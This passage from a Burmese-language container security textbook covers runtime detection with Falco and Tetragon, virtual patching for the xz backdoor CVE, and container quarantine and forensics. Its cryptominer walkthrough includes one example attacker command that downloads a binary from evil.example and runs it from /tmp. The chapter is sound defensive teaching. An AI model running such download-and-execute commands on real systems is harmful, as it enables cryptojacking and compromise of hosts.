+- `call: "security_file_permission"`: process တစ်ခုက ဖိုင်ဖတ်/ရေးတိုင်း kernel ခေါ်သော LSM hook function။
+- `selectors.matchArgs`: kernel ထဲတွင်ပင် `/etc/shadow` နှင့် `MAY_WRITE (2)` ဟုတ်မဟုတ် စစ်ထုတ်သည်။
+- `matchActions: Sigkill`: ကိုက်ညီပါက out-of-policy ရေးခွင့် မပြီးမြောက်မီ kernel ထဲမှ `SIGKILL` ချက်ချင်းပို့ပြီး event ကို user space သို့ သတင်းပို့သည်။
+
+**Inspektor Gadget** သည် alert/enforcement မလုပ်သော်လည်း Kubernetes pod တစ်ခုကို live attach လုပ်ပြီး execution, network, syscall, capabilities နှင့် file access များကို ကြည့်နိုင်သည်။ Incident ဖြစ်နေစဉ် ဘာတွေဖြစ်နေသလဲ တိုက်ရိုက်စစ်ရန်နှင့် staging တွင် baseline profile ယူ၍ Falco/Tetragon/seccomp policy ရေးရန် အလွန်အသုံးဝင်သည်။
+
+```bash
+# Kubernetes cluster တွင် prod namespace ရှိ search pod ၏ process exec နှင့် file open ကို live ကြည့်ခြင်း
+kubectl gadget run trace_exec:latest -n prod --podname search-7d9f
+kubectl gadget run trace_open:latest -n prod --podname search-7d9f
+```
+
+- `trace_exec` / `trace_open`: container/pod metadata ပါသော eBPF gadget များဖြစ်ပြီး baseline profiling အတွက် သုံးသည်။
+
+Docker host တွင် Falco `modern_ebpf` ကို စမ်းသပ်ရန် command ပုံစံမှာ အောက်ပါအတိုင်း ဖြစ်သည်-
+
+```bash
+docker run --rm -it --name falco \
+  --cap-drop ALL --cap-add CAP_BPF --cap-add CAP_PERFMON --cap-add CAP_SYS_RESOURCE \
+  -v /proc:/host/proc:ro -v /etc:/host/etc:ro \
+  falcosecurity/falco:0.39.2 falco -o engine.kind=modern_ebpf
+```
+
+- `-o engine.kind=modern_ebpf`: legacy kernel module အစား eBPF CO-RE engine ကို သုံးသည်။
+- `--cap-drop ALL --cap-add CAP_BPF --cap-add CAP_PERFMON --cap-add CAP_SYS_RESOURCE`: host sensor ကိုပင် `--privileged` နှင့် `/var/run/docker.sock` မပေးဘဲ least-privilege capability ဖြင့် ကန့်သတ်ထားသည်။ (ဤ chapter ၏ labs တွင် host kernel ကို မထိဘဲ `/var/tmp/lt_docker_d15_*` sandbox ဖြင့်သာ လေ့ကျင့်မည်။)
+
+### D.15.5 Prevention vs Alerting နှင့် Vulnerability Mitigation / Virtual Patching (15.4, 15.5) <SectionRef section="D.15" />
+
+Runtime tool က ပုံမှန်မဟုတ်သော အပြုအမူ တွေ့သည့်အခါ **ချက်ချင်း တား/သတ်မလား (Prevention)** သို့မဟုတ် **Alert ထုတ်ပြီး လူ/စနစ်ကို ဆုံးဖြတ်ခိုင်းမလား (Alerting)** ဟူသော ဆုံးဖြတ်ချက်သည် production တွင် အလွန်အရေးကြီးသည်။ စာအုပ်က အဓိက trade-off ၃ ခုကို ထောက်ပြထားသည်။
+
+1. **Synchronous vs Asynchronous Timing Gap:** User-space response engine (ဥပမာ Falco alert → webhook → process kill) သို့မဟုတ် လူသားဆုံးဖြတ်ချက်ကို စောင့်နေသည့် မီလီစက္ကန့်/စက္ကန့်အတွင်းမှာပင် attacker က secret ဖိုင်ကို ဖတ်ပြီး ပြင်ပသို့ exfiltrate လုပ်ပြီးသွားနိုင်သည်။ Tetragon ၏ **in-kernel synchronous `Sigkill`** သည် syscall မပြီးမြောက်မီ တားနိုင်၍ data မထွက်မီ ရပ်တန့်သည်။ ထို့အပြင် attacker က compromised web container ထဲ cryptominer child process တစ်ခု run ရန် ကြိုးစားချိန် miner exec ကိုသာ ပိတ်လိုက်လျှင် legitimate web process များက ပုံမှန်ဆက်လက်အလုပ်လုပ်နေနိုင်သည်။
+2. **Availability နှင့် Orchestrator Vicious Cycle:** Alert တက်တိုင်း pod ကို အလိုအလျောက် ဖျက်ပစ်လျှင် ဝန်ဆောင်မှု ပြတ်တောက်နိုင်သည့်အပြင် **vicious cycle** ဖြစ်တတ်သည်- security tool က compromised pod ကို သတ် → Kubernetes ReplicaSet က desired count ပြည့်အောင် တူညီသော vulnerable image ဖြင့် pod အသစ်ပြန်ဖွင့် → attacker က ထပ်တိုက်ခိုက် → security tool က ထပ်သတ် ဟူ၍ မဆုံးနိုင်သော crash-loop ဖြစ်သွားသည်။ ထို့ကြောင့် replica အလုံအလောက် ရှိမရှိ၊ အရင် version သို့ rollback လုပ်နိုင်မနိုင်၊ false positive ဖြစ်နိုင်ခြေ ရှိမရှိ စဉ်းစားရသည်။
+3. **Activity အမျိုးအစားအလိုက် တုံ့ပြန်ပုံ ခွဲခြားခြင်း:** NetworkPolicy ဖြင့် packet တစ်ခုကို drop လုပ်လိုက်ခြင်းသည် ပုံမှန်အားဖြင့် receiving app ကို crash မဖြစ်စေပါ။ သို့သော် file access ကို error code ပြန်ပေး၍ block လုပ်လိုက်လျှင် developer က error handling မရေးထားသော code path တွင် app crash ဖြစ်နိုင်သည်။ ထို့ကြောင့် ယေဘုယျ file access များကို **alert/log** လုပ်ပြီး၊ `/etc/shadow` သို့မဟုတ် `/etc/kubernetes/manifests` ကဲ့သို့ app crash ဖြစ်ခြင်းထက် breach ဖြစ်ခြင်းက ပိုဆိုးသော crown-jewel ဖိုင်များကိုသာ **block/Sigkill** လုပ်သင့်သည်။
+
+#### Dynamic Vulnerability Mitigation — Virtual Patching (Book 15.5)
+
+Zero-day သို့မဟုတ် critical CVE အသစ်တစ်ခု ထွက်လာချိန်တွင် base image ပြန်ဆောက်၊ test လုပ်၊ cluster အားလုံး deploy လုပ်ရန် နာရီပိုင်းမှ ရက်ပိုင်းထိ ကြာနိုင်သည်။ ထိုကြားကာလတွင် eBPF ၏ kernel ထဲ dynamic load နိုင်စွမ်းကို သုံးပြီး exploit လမ်းကြောင်းကို ချက်ချင်းစောင့်ကြည့်/ပိတ်ဆို့ခြင်းကို **<TermTooltip term="Virtual Patching" meaningMy="CVE အတွက် image rebuild နှင့် patch deploy မပြီးသေးမီ ကြားကာလတွင် eBPF runtime policy (ဥပမာ Tetragon TracingPolicy) ကို kernel ထဲ dynamic load ပြီး exploit လမ်းကြောင်းကို ချက်ချင်းထောက်လှမ်း သို့မဟုတ် ပိတ်ဆို့ထားခြင်း" sectionRef="D.15" />** ဟု ခေါ်သည်။
+
+စာအုပ်တွင် 2024 ခုနှစ်၏ နာမည်ကြီး **CVE-2024-3094 (`xzutils` / `liblzma` SSH backdoor)** ကို လက်တွေ့ဥပမာအဖြစ် ပြထားသည်။ SSH daemon (`/usr/sbin/sshd`) က vulnerable `liblzma` shared library ကို memory ထဲ map လုပ်မှသာ backdoor အသက်ဝင်သည်။ အောက်ပါ Tetragon `TracingPolicy` သည် LSM hook `security_mmap_file()` တွင် `sshd` က `liblzma.so.5.6.0` သို့မဟုတ် `5.6.1` ကို memory-map လုပ်ချိန် ချက်ချင်း detect လုပ်ပေးသည်။
+
+```yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: cve-2024-3094-xz-ssh
+spec:
+  kprobes:
+  - call: "security_mmap_file"
+    syscall: false
+    args:
+    - index: 0
+      type: "file"
+    selectors:
+    - matchBinaries:
+      - operator: "In"
+        values:
+        - "/usr/sbin/sshd"
+      matchArgs:
+      - index: 0
+        operator: "Postfix"
+        values:
+        - "liblzma.so.5.6.0"
+        - "liblzma.so.5.6.1"
+      matchActions:
+      - action: Post
+        rateLimit: "1m"
+```
+
+- `call: "security_mmap_file"`: shared library ကို memory map လုပ်ခွင့် စစ်သော LSM API hook။
+- `matchBinaries`: `/usr/sbin/sshd` process ဖြစ်မှသာ စစ်ထုတ်သဖြင့် အခြား process များပေါ် overhead မရှိ။
+- `matchArgs` (`index: 0`): memory-map လုပ်နေသော ဖိုင်သည် vulnerable library version ၂ ခုထဲမှ တစ်ခုဖြစ်လျှင် match ဖြစ်သည်။
+- `action: Post` + `rateLimit: "1m"`: alert flood မဖြစ်စေရန် ၁ မိနစ်လျှင် ၁ ကြိမ်သာ report ထုတ်သည် (လိုအပ်ပါက `Sigkill`/`Override` သို့ ပြောင်းပြီး block နိုင်)။
+
+Kubernetes တွင် policy ကို ချက်ချင်း rollout ပြီး စစ်ဆေးပုံ -
+
+```bash
+kubectl apply -f cve-2024-3094-xz-ssh.yaml
+kubectl get tracingpolicy cve-2024-3094-xz-ssh
+kubectl -n kube-system exec ds/tetragon -c tetragon -- tetra getevents -o compact --policy-names cve-2024-3094-xz-ssh
+```
+
+- `kubectl apply`: eBPF program ကို node အားလုံး၏ kernel ထဲ dynamic load ပြီး restart မလိုဘဲ စတင်ကာကွယ်သည်။
+- `tetra getevents -o compact`: matching event များကို process ancestry + pod identity နှင့်တကွ စစ်ဆေးသည်။
+
+### D.15.6 Alert ရပြီးနောက် တုံ့ပြန်ခြင်း: Containment, Quarantine နှင့် Forensic Capture (15.4) <SectionRef section="D.15" />
+
+Detection သည် alert ဖတ်ရုံ မဟုတ်ပါ။ မီးလောင်နေသည့်အခန်းကို ချက်ချင်း တံခါးပိတ်ပြီး (containment)၊ မီးလောင်ရာ အထောက်အထားများ မပျက်စီးစေဘဲ (forensic evidence)၊ ထို့နောက်မှ စုံစမ်းသကဲ့သို့ ဖြစ်သည်။ **<TermTooltip term="Container Quarantine" meaningMy="Compromise ဖြစ်သည်ဟုသံသယရှိသော container ကို မဖျက်သေးဘဲ network မှ ဖြတ်တောက်ထားခြင်း သို့မဟုတ် process များကို freeze လုပ်ထားခြင်း။ Evidence (memory, filesystem, logs) ကို မပျက်စေရန်နှင့် ဆက်လက်မပျံ့နှံ့စေရန် ဖြစ်သည်" sectionRef="D.15" />** တွင် အဆင့်များ၏ အစဉ်အလာသည် အသက်ဖြစ်သည်။
+
+1. **Network ဖြတ်ပါ** (lateral movement နှင့် data exfiltration ကို ချက်ချင်းရပ်ရန်)။
+2. **Process များကို freeze လုပ်ပါ** (RAM memory state မပျက်စေဘဲ attacker ၏ code execution ကို ရပ်ရန်)။
+3. **Evidence အပြည့်ယူပါ** (`diff`, `logs`, `inspect`, `export`/`commit`, **mounted volumes snapshot**) နှင့် cryptographic hash + strict permission ဖြင့် chain-of-custody ထိန်းပါ။
+4. **ထို့နောက်မှ** root cause ရှာ၊ vulnerable image ပြင်ပြီး container အသစ်ဖြင့် အစားထိုးပါ။
+
+`docker kill` / `docker rm -f` ကို ပထမဆုံး မလုပ်ပါနှင့်။ Container ကို ချက်ချင်းဖျက်လိုက်လျှင် writable overlay layer၊ memory ထဲရှိ fileless payload နှင့် active network socket evidence အားလုံး ပျောက်ဆုံးသွားသည်။
+
+```bash
+# (1) Network အားလုံးမှ ဖြတ်တောက်ခြင်း (custom network များလည်း သီးခြားဖြုတ်ပါ)
+docker network disconnect bridge lt_rw
+
+# (2) cgroup freezer ဖြင့် process အားလုံးကို memory မပျက်စေဘဲ freeze လုပ်ခြင်း
+docker pause lt_rw
+docker inspect -f '{{.State.Status}} paused={{.State.Paused}} nets={{json .NetworkSettings.Networks}}' lt_rw
+
+# (3) Forensic evidence directory (0700) ထဲ သိမ်းဆည်းခြင်း
+mkdir -m 0700 -p /var/tmp/lt_evidence_inc01
+docker diff lt_rw > /var/tmp/lt_evidence_inc01/diff.txt
+docker logs --timestamps lt_rw > /var/tmp/lt_evidence_inc01/logs.txt 2>&1
+docker inspect lt_rw > /var/tmp/lt_evidence_inc01/inspect.json
+docker export lt_rw -o /var/tmp/lt_evidence_inc01/rootfs.tar
+# Optionally snapshot as image: docker commit lt_rw forensic/lt_rw:inc01
+
+# (4) Chain-of-custody hash နှင့် read-only owner-only permission (0400)
+(cd /var/tmp/lt_evidence_inc01 && sha256sum diff.txt logs.txt inspect.json rootfs.tar > manifest.sha256)
+chmod 0400 /var/tmp/lt_evidence_inc01/*
+```
+
+- `docker network disconnect <net> <ctr>`: container ကို network မှ ဖြုတ်သည်။ Network တစ်ခုထက်ပို၍ ချိတ်ထားလျှင် အားလုံးဖြုတ်ရမည်။
+- `docker pause`: cgroup v2 freezer (`cgroup.freeze`) ကို သုံး၍ process အားလုံးကို ရပ်ထားသည် (`SIGSTOP` မဟုတ်၍ container ထဲ process က ရပ်ထားမှန်း မသိ)။ `inspect` output သည် `paused paused=true nets={}` ဖြစ်ရမည်။
+- `docker export` / `docker commit`: container ၏ rootfs ကို သိမ်းသည်။ **အရေးကြီးချက်- `export` နှင့် `commit` နှစ်ခုလုံးတွင် mounted volumes များ မပါဝင်ပါ။** Volume mount ရှိပါက သီးခြား volume snapshot/tarball ကိုပါ ယူရမည်။
+- `sha256sum` + `chmod 0400`: evidence ဖိုင်များ tamper မဖြစ်ကြောင်း integrity သက်သေနှင့် owner-only read-only ကာကွယ်မှုဖြစ်သည်။ Memory evidence လိုအပ်ပါက CRIU checkpoint (`podman container checkpoint --export=/var/tmp/lt_ckpt.tar.gz <ctr>`) သုံးနိုင်သော်လည်း memory dump ထဲ plaintext secret များ ပါဝင်နိုင်သဖြင့် တင်းကျပ်စွာ encrypt/protect လုပ်ပါ။
+
+#### Kubernetes တွင် Pod Quarantine လုပ်နည်း ၄ မျိုး (Book 15.4)
+
+Kubernetes တွင် `kubectl pause pod` ကဲ့သို့ native pause mechanism မရှိပါ။ ထို့ကြောင့် စာအုပ်က နည်း ၄ မျိုး ပေါင်းသုံးရန် အကြံပြုသည်-
+
+1. **NetworkPolicy ဖြင့် isolate ပြီး Label ခွဲထုတ်ခြင်း:** Compromised pod ၏ label ကို `quarantine=true` ပြောင်းပြီး Service/ReplicaSet selector မှ ခွဲထုတ်ပါ။ ReplicaSet က ကျန်းမာသော replacement pod အသစ်ဖန်တီးပေးမည်ဖြစ်ပြီး၊ quarantine label ကို ချိန်ထားသော deny-all NetworkPolicy က သံသယ pod ၏ ingress/egress အားလုံးကို ပိတ်ထားပေးမည်။
+2. **`kubectl debug` ephemeral container:** Distroless pod ထဲ forensic tool (`ss`, `lsof`) မပါသော်လည်း `kubectl debug` ဖြင့် read-only troubleshooting container ချိတ်၍ စုံစမ်းနိုင်သည် (break-glass RBAC + audit log ဖြင့်)။
+3. **Forensic Container Checkpointing (Kubelet Checkpoint API):** Kubelet ၏ Checkpoint API (CRIU အခြေခံ) ဖြင့် running container ၏ memory + filesystem state ကို archive ထုတ်ယူပြီး forensic workstation တွင် စစ်ဆေးနိုင်သည်။
+4. **Node Tainting:** Container escape သံသယရှိပါက ထို node ပေါ် pod အသစ်များ မချမိစေရန် node ကို taint လုပ်ထားပါ။
+
+```bash
+# (1) Pod ကို Service/ReplicaSet မှ ခွဲထုတ်ပြီး quarantine label တပ်ခြင်း
+kubectl -n prod label pod search-7d9f app- quarantine=true --overwrite
+# (2) Node ပေါ် workload အသစ် မတင်စေရန် taint လုပ်ခြင်း
+kubectl taint nodes worker-02 incident=quarantine:NoSchedule
+# (3) Ephemeral forensic container ဖြင့် စစ်ဆေးခြင်း (RBAC audited)
+kubectl -n prod debug search-7d9f -it --image=registry.example.internal/forensics:1.0 --target=search
+```
+
+### D.15.7 Runtime Detection Workflow: Cryptominer ဖြစ်ရပ်တစ်ခုကို အဆုံးမှအဆုံး လိုက်ကြည့်ခြင်း <SectionRef section="D.15" />
+
+သီအိုရီများကို တစ်စုတစ်စည်းတည်း မြင်ရန် cryptominer incident တစ်ခုကို အစမှအဆုံး လိုက်ကြည့်ပါ။ Web app container တွင် RCE ပြဿနာရှိ၍ တိုက်ခိုက်သူက shell ရပြီး `curl http://evil.example/xmrig -o /tmp/x && chmod +x /tmp/x && /tmp/x` ကို run သည်ဟု ထားပါ။
+
+| အဆင့် | တိုက်ခိုက်မှု | ဘယ် control က ကာကွယ်/ဖမ်းသနည်း |
+|---|---|---|
+| 1 | shell ရလာခြင်း | Falco "Shell Spawned in Container" alert + Tetragon process ancestry |
+| 2 | `curl` ဖြင့် download | egress default-deny (Chapter 12/13)၊ minimal/distroless image ထဲ `curl` မပါ |
+| 3 | `/tmp/x` ရေးခြင်း/run ခြင်း | `--read-only` + `--tmpfs /tmp:rw,noexec,nosuid` |
+| 4 | binary သို့မဟုတ် fileless run | Drift prevention (scan hash) / Tetragon `Sigkill` |
+| 5 | mining pool သို့ ချိတ်ခြင်း | NetworkPolicy + eBPF `connect` alert |
+
+ဤ table ၏ အဓိကသင်ခန်းစာမှာ **control တစ်ခုတည်းကို မှီမနေရ** ဟူသည်ဖြစ်သည်။ Read-only rootfs + `noexec` `/tmp` သည် အဆင့် ၃ တွင် disk dropper ကို ရပ်နိုင်သော်လည်း၊ attacker က `memfd_create` ဖြင့် fileless လုပ်နိုင်သဖြင့် အဆင့် ၄ ၏ eBPF exec enforcement နှင့် အဆင့် ၅ ၏ egress control လည်း မဖြစ်မနေ လိုအပ်သည်။ SOC တွင် incident များကို ချိတ်ဆက်နိုင်ရန် Falco rule များတွင် MITRE ATT&CK for Containers tags (`mitre_execution`, `mitre_persistence`, `mitre_command_and_control`) ထည့်ပေးရသည်။
+
+Detection tool ကိုယ်တိုင်၏ ကျန်းမာရေးကိုလည်း အမြဲစောင့်ကြည့်ပါ။ Sensor crash ဖြစ်ခြင်း သို့မဟုတ် ring buffer ပြည့်၍ event များ drop ဖြစ်နေချိန်တွင် alert မထွက်သဖြင့် **"တိတ်ဆိတ်နေခြင်း" သည် "လုံခြုံနေခြင်း" မဟုတ်ပါ။** Falco ၏ `syscall_event_drops` metric နှင့် Tetragon ၏ `tetragon_events_total` / lost-events metric များကို Prometheus/Grafana alert ချိတ်ထားပါ။ Policy အသစ်တိုင်းကို **audit mode (log-only) → alert (tuned exceptions) → enforce (`Sigkill`)** ဟူ၍ staging baseline ဖြင့် အဆင့်ဆင့် တိုးမြှင့်ပါ။
+
+### D.15.8 Runtime Protection Security & Pitfalls (Security-by-Default) <SectionRef section="D.15" />
+
+<Warning title="Pitfall 1: Writable Root Filesystem နှင့် Image Drift ကို မစောင့်ကြည့်ခြင်း">
+**Breach Pattern:** Container ကို default (writable rootfs + executable `/tmp`) ဖြင့် run ပြီး တိုက်ခိုက်သူက `/tmp` သို့မဟုတ် `/usr/bin` ထဲ miner/webshell ချထားနိုင်သည်။ Team က `docker diff` / `podman diff` ကို မစစ်ဆေးသဖြင့် ရက်ပေါင်းများစွာ မသိဘဲ persistence ဖြစ်နေသည်။
+
+**Secure Default:** `docker run --read-only --tmpfs /tmp:rw,noexec,nosuid,size=16m --cap-drop ALL --security-opt no-new-privileges:true --user 10001:10001 <image>` (Compose တွင် `read_only: true`, `tmpfs: [/tmp:rw,noexec,nosuid,size=16m]`, `cap_drop: [ALL]`, `security_opt: [no-new-privileges:true]`)။
+
+**Negative Verification Test:** `docker exec <ctr> sh -c 'touch /usr/bin/x'` သည် `Read-only file system` ဖြင့် ပျက်ရမည်၊ `docker exec <ctr> sh -c 'cp /bin/true /tmp/t && /tmp/t'` သည် `Permission denied` (`noexec`) ဖြစ်ရမည်၊ `docker diff <ctr>` သည် ဗလာဖြစ်ရမည်။
+</Warning>
+
+<Warning title="Pitfall 2: Detection Sensor ကို Over-Privileged လုပ်ခြင်း၊ Alert Fatigue နှင့် မစမ်းထားသော Enforce">
+**Breach Pattern:** Falco/Tetragon agent ကို `--privileged` + `/var/run/docker.sock` mount ဖြင့် run သဖြင့် sensor ကိုယ်တိုင် compromise ဖြစ်လျှင် host တစ်ခုလုံး ဆုံးရှုံးသည်။ တစ်ဖက်တွင် noisy rule များကြောင့် alert ထောင်ချီတက်ပြီး မည်သူမျှ မဖတ်တော့ခြင်း (alert fatigue)၊ သို့မဟုတ် staging တွင် audit မလုပ်ဘဲ `Sigkill` တိုက်ရိုက်ဖွင့်၍ startup script (`find`, `logrotate`) ကို သတ်ပစ်ကာ production ကျခြင်း ဖြစ်တတ်သည်။
+
+**Secure Default:** Sensor DaemonSet ကို သီးသန့် `security` namespace တွင် ထားပြီး `modern_ebpf` နှင့် လိုအပ်သော capability (`CAP_BPF`, `CAP_PERFMON`, `CAP_SYS_RESOURCE`) သာပေးပါ၊ `docker.sock` မ mount ပါနှင့်။ Policy ကို `audit → alert → enforce` အဆင့်ဆင့် တိုးမြှင့်ပြီး initialization phase exception များကို တိကျစွာ သတ်မှတ်ပါ။
+
+**Negative Verification Test:** Staging တွင် container ထဲ `sh` ဖွင့်၍ alert ထွက်ကြောင်း၊ `/etc/shadow` ရေးကြည့်လျှင် process `Killed` ဖြစ်ကြောင်း၊ ပုံမှန် traffic နှင့် startup lifecycle ကို မဟန့်ကြောင်း စစ်ဆေးပါ။ `kubectl -n security get ds -o yaml | grep -E 'privileged:|docker\.sock'` သည် ဗလာဖြစ်ရမည်။
+</Warning>
+
+<Warning title="Pitfall 3: Incident တွင် Container ကို ချက်ချင်း ဖျက်ပစ်ခြင်း၊ Evidence ကို Tamper ဖြစ်စေနိုင်သောနည်းဖြင့် သိမ်းခြင်း">
+**Breach Pattern:** Alert ရသည်နှင့် `docker rm -f` သို့မဟုတ် `kubectl delete pod` လုပ်လိုက်သဖြင့် writable layer, process memory (fileless payload), active socket နှင့် mounted volume evidence အားလုံး ပျောက်ဆုံးကာ root cause မသိနိုင်တော့ပါ။ ထို့အပြင် evidence ကို `0644` ဖြင့် shared `/tmp` တွင် သိမ်းသဖြင့် အခြား user/attacker က ဖတ်/ပြင်နိုင်သည်။
+
+**Secure Default:** Containment order - `network disconnect` → `pause` (K8s တွင် deny-all quarantine label + node taint) → `diff/logs/inspect/export` + volume snapshot → `sha256sum` manifest + `chmod 0400` (directory `0700`, သို့မဟုတ် write-once object-lock bucket) → စုံစမ်းမှုအတည်ပြုပြီးမှ `rm`။
+
+**Negative Verification Test:** `docker inspect -f '{{.State.Paused}} {{json .NetworkSettings.Networks}}' <ctr>` သည် `true {}` ပြရမည်။ `(cd /var/tmp/lt_evidence_inc01 && sha256sum -c manifest.sha256)` သည် ဖိုင်တိုင်း `OK` ပြရမည်၊ `stat -c '%a' /var/tmp/lt_evidence_inc01/*` သည် `400` ဖြစ်ရမည်။
+</Warning>
+
+<Warning title="Pitfall 4: Legacy LD_PRELOAD, ptrace သို့မဟုတ် Third-Party Kernel Module ကို အားကိုးခြင်း">
+**Breach Pattern:** `LD_PRELOAD` အခြေခံ legacy agent ကို Go/Rust static binary container များပေါ် သုံးမိ၍ attacker ၏ static payload ကို လုံးဝမမြင်ဘဲ ကျော်သွားသည်။ သို့မဟုတ် Rocky Linux 9 production node ပေါ် unverified third-party kernel module တင်၍ kernel panic ဖြင့် host တစ်ခုလုံး ကျသွားသည်။
+
+**Secure Default:** Host တွင် `/sys/kernel/btf/vmlinux` ပါသော kernel (Rocky Linux 9/10 default) ပေါ်တွင် eBPF CO-RE (`modern_ebpf` / Tetragon) ကိုသာ သုံးပါ။ `CAP_SYS_PTRACE` ကို app container များတွင် ဘယ်တော့မှ မပေးဘဲ `/proc/sys/kernel/yama/ptrace_scope` ကို `1` (သို့မဟုတ် `2`) ထားပါ။
+
+**Negative Verification Test:** `ls /sys/kernel/btf/vmlinux` ရှိရမည်၊ `lsmod | grep -i falco` သည် legacy kernel module မရှိကြောင်း ဗလာဖြစ်ရမည်၊ `cat /proc/sys/kernel/yama/ptrace_scope` သည် `0` မဖြစ်ရ။
+</Warning>
+
+### D.15.9 What to Keep: Runtime Protection Decision Matrix နှင့် Mental Model <SectionRef section="D.15" />
+
+**Mental model:** Build-time controls (image scan, SBOM, Cosign) သည် တံခါးသော့၊ Chapter 10 isolation (seccomp, SELinux) သည် အခန်းနံရံ၊ Chapter 15 runtime protection သည် CCTV နှင့် လုံခြုံရေးအစောင့် ဖြစ်သည်။ Shared host kernel သည် syscall အားလုံး ဖြတ်သန်းရသော လမ်းဆုံဖြစ်၍ eBPF CO-RE ဖြင့် sidecar မလိုဘဲ static Go/Rust binary နှင့် fileless execution အထိ မြင်နိုင်/တားနိုင်သည်။
+
+| လိုအပ်ချက် | နည်းလမ်း | Command / Config |
+|---|---|---|
+| Drift ကာကွယ်ရန် | Read-only rootfs + `noexec` tmpfs | `--read-only --tmpfs /tmp:rw,noexec,nosuid,size=16m` |
+| Drift စစ်ဆေးရန် | Overlay filesystem diff | `docker diff <ctr>` / `podman diff <ctr>` |
+| Baseline & Live Debug | eBPF host tools / K8s gadgets | `execsnoop`, `opensnoop`, `kubectl gadget run trace_exec` |
+| Rule-Based Alert | Falco (`modern_ebpf` CO-RE) | YAML `condition` / `output` / `priority` |
+| In-Kernel Enforcement | Tetragon `TracingPolicy` (LSM) | `security_file_permission` + `matchActions: Sigkill` |
+| CVE Virtual Patching | Dynamic eBPF LSM hook | `security_mmap_file` (`CVE-2024-3094` `sshd` + `liblzma`) |
+| Docker/Podman Quarantine | Network ဖြတ် → Freeze → Evidence | `network disconnect` → `pause` → `diff/logs/export` + volume + `sha256sum` (`0400`) |
+| K8s Pod Quarantine | Label isolate + Debug + Checkpoint + Taint | deny-all `NetworkPolicy`, `kubectl debug`, Checkpoint API, `kubectl taint` |
+
+မှတ်ထားရန် အချက် ၆ ချက် - (၁) Image တစ်ခုချင်းစီအတွက် network, executable, file, user ၄ ဖက်စလုံး runtime profile သတ်မှတ်ပြီး startup phase နှင့် steady-state phase ကို ခွဲခြားပါ။ (၂) `LD_PRELOAD`, `ptrace`, legacy kernel module အစား verifier ပါသော eBPF CO-RE (Falco `modern_ebpf`, Tetragon) ကို သုံးပါ။ (၃) Falco သည် user-space alert-first ဖြစ်ပြီး Tetragon သည် in-kernel filtering နှင့် synchronous `Sigkill` enforcement + virtual patching ပေးသည်။ (၄) Policy တိုင်း (အထူးသဖြင့် AI-generated profile) ကို `audit → alert → enforce` အဆင့်ဆင့် စမ်းပြီး crash-loop risk ကို စစ်ပါ။ (၅) Incident တွင် network ဖြတ် → freeze → evidence (volumes ပါအဝင်) → `sha256sum` + `0400` → ထို့နောက်မှ ဖျက်ပါ။ (၆) Sensor ကိုယ်တိုင်ကို least privilege ထားပြီး dropped-event metric များကို စောင့်ကြည့်ပါ။ နောက် chapter (D.16) တွင် ဤ runtime controls များအားလုံးကို OWASP Top 10 နှင့် ချိတ်ဆက်ကာ end-to-end production defense-in-depth checklist အဖြစ် ပေါင်းစည်းမည်။
